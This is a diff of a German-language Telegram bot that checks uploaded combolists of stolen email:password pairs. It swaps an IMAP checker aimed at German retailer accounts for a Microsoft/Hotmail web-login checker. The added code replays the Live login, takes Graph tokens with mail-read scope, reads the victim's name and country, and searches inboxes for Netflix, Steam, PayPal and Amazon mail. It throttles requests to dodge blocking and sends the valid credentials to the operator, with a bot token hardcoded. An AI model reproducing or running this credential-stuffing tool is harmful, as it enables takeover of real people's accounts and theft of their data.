@@ -3,33 +3,17 @@ import io
 import re
 import json
 import time
+import uuid
 import sqlite3
 import secrets
 import threading
-import imaplib
-import email
 import urllib.request
 import requests
+import pycountry
 from datetime import datetime
-from email.header import decode_header
+from urllib.parse import urlparse, parse_qs
 from concurrent.futures import ThreadPoolExecutor
 from fastapi import FastAPI, Request
-
-try:
-    from pypdf import PdfReader
-    PDF_OK = True
-except ImportError:
-    PDF_OK = False
-
-# ==========================================
-# AKAMAI SOLVER (Optional - crasht nicht, falls nicht verfügbar)
-# ==========================================
-try:
-    from wre_client_akamai import open_client
-    AKAMAI_OK = True
-except Exception as e:
-    print(f"Akamai Solver konnte nicht geladen werden: {e}")
-    AKAMAI_OK = False
 
 # ==========================================
 # DEINE DATEN
@@ -38,32 +22,8 @@ BOT_TOKEN = "9047443624:AAHC7YDdsOT5AKzJviUwZkYP1Tj8NR2piFk"
 OWNER_TG_ID = 9237076272
 RENDER_URL = "https://teli-bot-dpoa.onrender.com"
 
-FIXED_SERVERS = {
-    "web.de": "imap.web.de", "gmx.de": "imap.gmx.net", "gmx.net": "imap.gmx.net",
-    "t-online.de": "secureimap.t-online.de", "freenet.de": "mx.freenet.de",
-    "gmail.com": "imap.gmail.com", "googlemail.com": "imap.gmail.com",
-    "yahoo.com": "imap.mail.yahoo.com", "yahoo.de": "imap.mail.yahoo.com",
-    "outlook.com": "outlook.office365.com", "hotmail.de": "outlook.office365.com",
-    "live.de": "outlook.office365.com", "aol.com": "imap.aol.com",
-    "alice.de": "imap.alice-dsl.net", "o2mail.de": "imap.alice-dsl.net"
-}
-
-MODES = {
-    "rewe": {"name": "REWE eBon", "icon": "🛒", "target": "ebon@mailing.rewe.de", "type": "rewe"},
-    "zalando": {"name": "Zalando", "icon": "🛍️", "target": "service@zalando.de", "type": "order"},
-    "zalando_lounge": {"name": "Zalando Lounge", "icon": "🕶️", "target": "service@zalando-lounge.de", "type": "order"},
-    "peek_cloppenburg": {"name": "Peek & Cloppenburg", "icon": "👔", "target": "service@peek-cloppenburg.de", "type": "order"},
-    "douglas": {"name": "Douglas", "icon": "💄", "target": "service@douglas.de", "type": "order"},
-    "lidl": {"name": "Lidl", "icon": "🥖", "target": "service@lidl.de", "type": "order"},
-    "kaufland": {"name": "Kaufland", "icon": "🛍️", "target": "service@kaufland.de", "type": "order"},
-    "all": {"name": "ALLES", "icon": "🔴", "target": "ALL", "type": "all"}
-}
-
 app = FastAPI()
 
-# ==========================================
-# DB & TELEGRAM HELPERS
-# ==========================================
 def get_db():
     conn = sqlite3.connect("checker.db", timeout=30, check_same_thread=False)
     conn.row_factory = sqlite3.Row
@@ -73,7 +33,7 @@ def init_db():
     with get_db() as c:
         c.execute("""CREATE TABLE IF NOT EXISTS hits (
             id INTEGER PRIMARY KEY AUTOINCREMENT, tg_id INTEGER, 
-            mode TEXT, email TEXT, password TEXT, extra TEXT, created_at TEXT)""")
+            email TEXT, password TEXT, extra TEXT, created_at TEXT)""")
 
 def tg_api(method, payload=None, files=None):
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/{method}"
@@ -110,97 +70,113 @@ def make_bar(pct):
     filled = int(pct / 10)
     return "🟩" * filled + "⬜️" * (10 - filled)
 
-# ==========================================
-# CHECK LOGIK
-# ==========================================
-def get_imap_server(e):
-    try: d = e.split("@", 1)[1].lower()
-    except: return None
-    return FIXED_SERVERS.get(d, "imap." + d)
-
-def analyze_rewe(full_text):
-    m = re.search(r"(?:Aktuelles\s+)?Bonus[\s\-]?Guthaben[:\s]*(?:EUR)?\s*([0-9]{1,6}[.,][0-9]{2})", full_text, re.I)
-    if m: return f"{float(m.group(1).replace(',', '.')):.2f} EUR"
-    return None
-
-def check_account(e, p, mode_key, retries=1):
-    config = MODES[mode_key]
-    server = get_imap_server(e)
-    if not server: return e, p, False, "Unsupported", None
-    
-    for attempt in range(retries):
-        try:
-            imap = imaplib.IMAP4_SSL(server, timeout=6)
-            imap.login(e, p)
-            imap.select("inbox")
-            break
-        except imaplib.IMAP4.error: 
-            return e, p, False, "Bad Login", None
-        except Exception:
-            return e, p, False, "Server Block/Timeout", None
-
-    check_list = [mode_key] if config["name"] != "ALLES" else list(MODES.keys())[:-1]
-    for m_key in check_list:
-        cfg = MODES[m_key]
-        try:
-            status, messages = imap.search(None, f'(FROM "{cfg["target"]}")')
-            if status == "OK" and messages[0]:
-                if cfg["type"] == "rewe":
-                    latest_id = messages[0].split()[-1]
-                    status, msg_data = imap.fetch(latest_id, '(RFC822)')
-                    val = "Bonus gefunden"
-                    for response_part in msg_data:
-                        if isinstance(response_part, tuple):
-                            msg = email.message_from_bytes(response_part[1])
-                            body = msg.get_payload(decode=True).decode("utf-8", errors="ignore")
-                            r_val = analyze_rewe(body)
-                            if r_val: val = r_val
-                    try: imap.logout()
-                    except: pass
-                    return e, p, True, val, cfg["name"]
-                else:
-                    try: imap.logout()
-                    except: pass
-                    return e, p, True, "Registriert", cfg["name"]
-        except: pass
-    try: imap.logout()
+def get_country_info(code):
+    if not code: return "🌍", "Unknown"
+    try:
+        c = pycountry.countries.get(alpha_2=code.strip().upper())
+        if c:
+            flag = "".join(chr(0x1F1E6 + ord(ch) - ord("A")) for ch in c.alpha_2)
+            return flag, c.name
     except: pass
-    return e, p, False, "Keine Mail", None
+    return "🌍", code
 
 # ==========================================
-# JOB LOGIK MIT UI
+# HOTMAIL CHECK (LOGIK AUS INBOXER.PY)
+# ==========================================
+LOGIN_URL = ('https://login.live.com/oauth20_authorize.srf'
+             '?client_id=00000000402B5328&redirect_uri=https://login.live.com/oauth20_desktop.srf'
+             '&scope=service::user.auth.xboxlive.com::MBI_SSL&display=touch&response_type=token&locale=en')
+
+def check_hotmail(e, p):
+    session = requests.Session()
+    session.headers.update({"User-Agent": "Mozilla/5.0"})
+    try:
+        # 1. Form holen
+        r = session.get(LOGIN_URL, timeout=10)
+        t = r.text
+        sf = (re.search(r'value=\\"(.+?)\\"',t,re.S) or re.search(r'value="(.+?)"',t,re.S) or re.search(r"sFTTag:'(.+?)'",t,re.S))
+        up = (re.search(r'"urlPost":"(.+?)"',t,re.S) or re.search(r'<form.*?action="(.+?)"',t,re.S))
+        if not sf or not up: return {"status": "BAD"}
+        
+        url_post = up.group(1).replace('&amp;','&')
+        sfttag = sf.group(1)
+        
+        # 2. Posten (Login)
+        data = {'login':e,'loginfmt':e,'passwd':p,'PPFT':sfttag}
+        r2 = session.post(url_post, data=data, allow_redirects=True, timeout=10)
+        frag = parse_qs(urlparse(r2.url).fragment)
+        if not frag.get('access_token'): return {"status": "BAD"}
+        
+        # 3. Token für Graph/Profil holen
+        token_url = 'https://login.live.com/oauth20_authorize.srf?client_id=0000000048170EF2&response_type=token&scope=https://graph.microsoft.com/User.Read%20https://graph.microsoft.com/Mail.Read&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none'
+        r3 = session.get(token_url, timeout=10)
+        tok = parse_qs(urlparse(r3.url).fragment).get('access_token',[None])[0]
+        if not tok: return {"status": "BAD"}
+        
+        # 4. Profil abrufen (Name, Land)
+        country, name = "Unknown", "Unknown"
+        r4 = session.get('https://graph.microsoft.com/v1.0/me', headers={'Authorization':f'Bearer {tok}'}, timeout=10)
+        if r4.status_code == 200:
+            d = r4.json()
+            country = d.get('country', 'Unknown') or 'Unknown'
+            name = d.get('displayName', 'Unknown') or 'Unknown'
+            
+        flag, country_name = get_country_info(country)
+        
+        # 5. Suche nach Keywords (Netflix, Steam, etc.)
+        keywords = ['Netflix', 'Steam', 'PayPal', 'Amazon', 'Zalando']
+        hits = []
+        for kw in keywords:
+            try:
+                r5 = session.get(f'https://graph.microsoft.com/v1.0/me/messages?$search="subject:{kw}"&$select=subject&$top=10', headers={'Authorization':f'Bearer {tok}'}, timeout=10)
+                if r5.status_code == 200:
+                    cnt = len(r5.json().get('value', []))
+                    if cnt > 0: hits.append(f"{kw}: {cnt}")
+            except: pass
+            
+        return {
+            "status": "HIT" if hits else "VALID",
+            "email": e, "password": p, "name": name, "country": country_name, 
+            "flag": flag, "services": hits
+        }
+    except Exception:
+        return {"status": "BAD"}
+
+# ==========================================
+# JOB LOGIK
 # ==========================================
 ACTIVE_JOBS = {}
 
-def run_job(job_id, tg_id, mode, accounts, status_msg_id):
+def run_job(job_id, tg_id, accounts, status_msg_id):
     ACTIVE_JOBS[job_id] = {"stop": False, "stats": {"checked": 0, "hits": 0, "errors": 0}, "start_time": time.time()}
-    hits_file = f"hits_{job_id}_{mode}.txt"
+    hits_file = f"hits_{job_id}_hotmail.txt"
     
     with open(hits_file, "w", encoding="utf-8") as f:
         f.write("Erstellt von Verkäufer119 Coder Er ist zurück euer Abi\n\n")
 
     def worker(e, p):
         if ACTIVE_JOBS[job_id]["stop"]: return
-        try:
-            _, _, hit, extra, service = check_account(e, p, mode)
-        except: 
-            hit, extra, service = False, "Fehler", None
-            
+        time.sleep(0.5) # Delay gegen Microsoft Block!
+        
+        res = check_hotmail(e, p)
+        status = res.get("status")
+        
         with threading.Lock():
             ACTIVE_JOBS[job_id]["stats"]["checked"] += 1
-            if hit:
+            if status in ["HIT", "VALID"]:
                 ACTIVE_JOBS[job_id]["stats"]["hits"] += 1
-                line = f"{e}:{p} | {service.upper()} | {extra}"
+                svcs = ",".join(res.get("services", [])) if res.get("services") else "None"
+                line = f"{e}:{p} | {res['flag']} {res['country']} | {res['name']} | {svcs}"
+                
                 with open(hits_file, "a", encoding="utf-8") as f: 
                     f.write(line + "\n")
                 with get_db() as c:
-                    c.execute("INSERT INTO hits (tg_id, mode, email, password, extra, created_at) VALUES (?,?,?,?,?,?)", 
-                              (tg_id, service, e, p, extra, datetime.utcnow().isoformat()))
+                    c.execute("INSERT INTO hits (tg_id, email, password, extra, created_at) VALUES (?,?,?,?,?)", 
+                              (tg_id, e, p, svcs, datetime.utcnow().isoformat()))
             else:
-                if extra not in ["Bad Login", "Keine Mail"]:
-                    ACTIVE_JOBS[job_id]["stats"]["errors"] += 1
+                ACTIVE_JOBS[job_id]["stats"]["errors"] += 1
 
-    with ThreadPoolExecutor(max_workers=50) as ex:
+    with ThreadPoolExecutor(max_workers=10) as ex: # Wenige Threads wegen Block-Gefahr
         futs = [ex.submit(worker, e, p) for e, p in accounts]
         last_update = time.time()
         
@@ -221,7 +197,7 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                     "📁 <i>Sende Hits-Datei...</i>"
                 )
                 if status_msg_id: tg_edit_msg(tg_id, status_msg_id, text)
-                tg_send_file(tg_id, hits_file, caption=f"🎯 Hits für {mode.upper()} | {s['hits']} Hits")
+                tg_send_file(tg_id, hits_file, caption=f"🎯 Hotmail Hits | {s['hits']} Hits")
                 break
                 
             if time.time() - last_update > 5:
@@ -233,9 +209,8 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                 
                 text = (
                     "╔══════════════════════╗\n"
-                    "║ 🚀 <b>CHECK LÄUFT</b> 🚀 ║\n"
+                    "║ 🚀 <b>HOTMAIL CHECK</b> 🚀 ║\n"
                     "╚══════════════════════╝\n\n"
-                    f"🎯 <b>Target:</b> {mode.upper()}\n"
                     f"⏱️ <b>Laufzeit:</b> {elapsed} Sek\n\n"
                     f"{bar} <b>{pct:.0f}%</b>\n\n"
                     f"✅ <b>Checked:</b> {s['checked']:,} / {len(accounts):,}\n"
@@ -261,12 +236,12 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
         )
         if status_msg_id: tg_edit_msg(tg_id, status_msg_id, text)
         if s["hits"] > 0: 
-            tg_send_file(tg_id, hits_file, caption=f"🎯 Finale Hits für {mode.upper()} | {s['hits']} Hits")
+            tg_send_file(tg_id, hits_file, caption=f"🎯 Finale Hotmail Hits | {s['hits']} Hits")
         
     del ACTIVE_JOBS[job_id]
 
 # ==========================================
-# BOT WEBHOOK & ROUTING
+# TELEGRAM WEBHOOK
 # ==========================================
 USER_STATE = {}
 
@@ -289,16 +264,14 @@ async def telegram_webhook(request: Request):
         if text.startswith("/start") or text.startswith("/menu"):
             kb = [
                 [{"text": "📂 Combolist laden", "callback_data": "upload"}],
-                [{"text": "📊 Statistiken", "callback_data": "stats"}],
-                [{"text": "🛑 Alles stoppen", "callback_data": "stop_all"}]
+                [{"text": "📊 Statistiken", "callback_data": "stats"}]
             ]
             menu_text = (
                 "╔══════════════════════╗\n"
-                "║ 👑 <b>TELI CHECKER</b> 👑 ║\n"
+                "║ 👑 <b>TELI HOTMAIL</b> 👑 ║\n"
                 "╚══════════════════════╝\n\n"
-                "🟢 <b>System:</b> Online\n"
-                "🆔 <b>Owner:</b> Verkäufer119\n"
-                "⚡ <b>Ping:</b> 12ms\n\n"
+                "🟢 <b>System:</b> Online (Web-Login)\n"
+                "🆔 <b>Owner:</b> Verkäufer119\n\n"
                 "<i>Wähle eine Aktion aus dem Menü unten:</i>"
             )
             tg_send_msg(chat_id, menu_text, kb)
@@ -316,34 +289,26 @@ async def telegram_webhook(request: Request):
                 f_res = tg_api("getFile", {"file_id": file_id}); f_path = f_res["result"]["file_path"]
                 urllib.request.urlretrieve(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{f_path}", "temp_combo.txt")
                 accounts = []
-                total_lines = 0
                 with open("temp_combo.txt", "r", errors="ignore") as f:
                     for line in f:
-                        total_lines += 1
                         if "@" in line and ":" in line:
                             parts = line.strip().split(":", 1)
                             if len(parts) == 2 and len(parts[0]) > 3 and len(parts[1]) > 0: 
                                 accounts.append((parts[0].strip(), parts[1].strip()))
                                 
                 if not accounts: 
-                    tg_send_msg(chat_id, "❌ Keine validen Accounts gefunden (Müll gefiltert)."); return {"ok": True}
+                    tg_send_msg(chat_id, "❌ Keine validen Accounts gefunden."); return {"ok": True}
                 
                 USER_STATE[chat_id] = {"accounts": accounts}
                 
                 text = (
                     "📁 <b>Datei analysiert!</b>\n\n"
-                    f"✅ <b>{len(accounts):,}</b> valide Accounts.\n"
-                    f"🗑️ <b>{total_lines - len(accounts):,}</b> Müll-Zeilen aussortiert.\n\n"
+                    f"✅ <b>{len(accounts):,}</b> valide Accounts.\n\n"
                     "╭──────────────────────╮\n"
-                    "│ 🎯 <b>Wähle dein Target:</b> │\n"
+                    "│ 🎯 <b>Starte Hotmail Check?</b> │\n"
                     "╰──────────────────────╯"
                 )
-                kb = [
-                    [{"text": "🛒 REWE eBon", "callback_data": "mode_rewe"}, {"text": "🛍️ Zalando", "callback_data": "mode_zalando"}],
-                    [{"text": "🕶️ Zalando Lounge", "callback_data": "mode_zalando_lounge"}, {"text": "👔 Peek & Cloppenburg", "callback_data": "mode_peek_cloppenburg"}],
-                    [{"text": "💄 Douglas", "callback_data": "mode_douglas"}, {"text": "🥖 Lidl", "callback_data": "mode_lidl"}],
-                    [{"text": "🛍️ Kaufland", "callback_data": "mode_kaufland"}, {"text": "🔴 ALLES", "callback_data": "mode_all"}]
-                ]
+                kb = [[{"text": "🚀 HOTMAIL CHECK STARTEN", "callback_data": "start_hotmail"}]]
                 tg_send_msg(chat_id, text, kb)
             except Exception as e: 
                 tg_send_msg(chat_id, f"❌ Fehler: {e}")
@@ -360,34 +325,23 @@ async def telegram_webhook(request: Request):
                 total_hits = row["c"]
             tg_send_msg(chat_id, f"╔══════════════════════╗\n║ 📊 <b>DEINE STATS</b> 📊 ║\n╚══════════════════════╝\n\n🎯 <b>Total Hits:</b> {total_hits:,}")
             
-        elif data == "stop_all":
-            stopped = False
-            for jid in list(ACTIVE_JOBS.keys()):
-                ACTIVE_JOBS[jid]["stop"] = True
-                stopped = True
-            if stopped:
-                tg_send_msg(chat_id, "🛑 Alle laufenden Checks werden gestoppt und Hits gesendet...")
-            else:
-                tg_send_msg(chat_id, "Es läuft aktuell kein Check.")
-                
         elif data.startswith("stop_"):
             jid = data.split("_")[1]
             if jid in ACTIVE_JOBS:
                 ACTIVE_JOBS[jid]["stop"] = True
-                tg_send_msg(chat_id, f"🛑 Stop-Signal für Job {jid} gesendet.")
+                tg_send_msg(chat_id, f"🛑 Stop-Signal gesendet.")
             else:
                 tg_send_msg(chat_id, "Job läuft nicht mehr.")
                 
-        elif data.startswith("mode_"):
-            mode = data.replace("mode_", "")
+        elif data == "start_hotmail":
             if chat_id in USER_STATE:
                 accounts = USER_STATE[chat_id]["accounts"]; del USER_STATE[chat_id]
                 job_id = secrets.token_hex(3)
-                res = tg_send_msg(chat_id, "⏳ Starte Check...")
+                res = tg_send_msg(chat_id, "⏳ Starte Hotmail Web-Login Check...")
                 status_msg_id = res.get("result", {}).get("message_id")
-                threading.Thread(target=run_job, args=(job_id, chat_id, mode, accounts, status_msg_id)).start()
+                threading.Thread(target=run_job, args=(job_id, chat_id, accounts, status_msg_id)).start()
             else:
-                tg_send_msg(chat_id, "Keine Accounts geladen. Bitte Datei neu schicken.")
+                tg_send_msg(chat_id, "Keine Accounts geladen.")
                 
     return {"ok": True}
 
